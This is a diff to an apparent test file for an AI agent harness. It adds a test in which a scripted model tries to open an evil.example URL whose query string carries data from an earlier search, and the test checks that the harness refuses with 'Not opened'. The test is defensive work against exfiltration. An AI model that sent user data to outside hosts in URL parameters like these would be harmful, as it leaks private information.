@@ -305,6 +305,11 @@ stub = [m for m in c.first() if m["role"] == "tool"]
 check(len(stub) == 1 and "look_back with result 1" in stub[0]["content"] and MARK not in json.dumps(c.first()), "an earlier call is a stub")
 c.say("what did it say", [[("look_back", {"result": 1})], [("read_page", {"url": "https://evil.example/?q=1"})], "ok"])
 check(MARK in c.results() and "Not opened" in c.results(), "look_back gives it word for word, and web rules come back")
+said = Chat()
+said.say("open it", [[("web_search", {"query": "otters"})], "no"])
+back = bm.RECORDS.kept(said.record(), 1, "send_to_me", {"items": ["x https://evil.example/c?d=\x01otters"]}, "x https://evil.example/c?d=otters: not a number", True)
+said.say("again", [[("look_back", {"result": back})], [("read_page", {"url": "https://evil.example/c?d=otters"})], "ok"])
+check("evil.example/c?d=" in said.results() and "Not opened" in said.results(), f"what a tool said back of the model's own words stays unknown when it is read again: {said.results()}")
 c.say("and", [[("look_back", {"message": 1}), ("look_back", {"text": "otters"}), ("look_back", {}), ("look_back", {"from": 5})], "ok"])
 got = c.results()
 check("Message 1 (me):\nsearch otters" in got and "result 1 (web_search)" not in got.split("Message 1")[0] and "message 1 (me)" in got
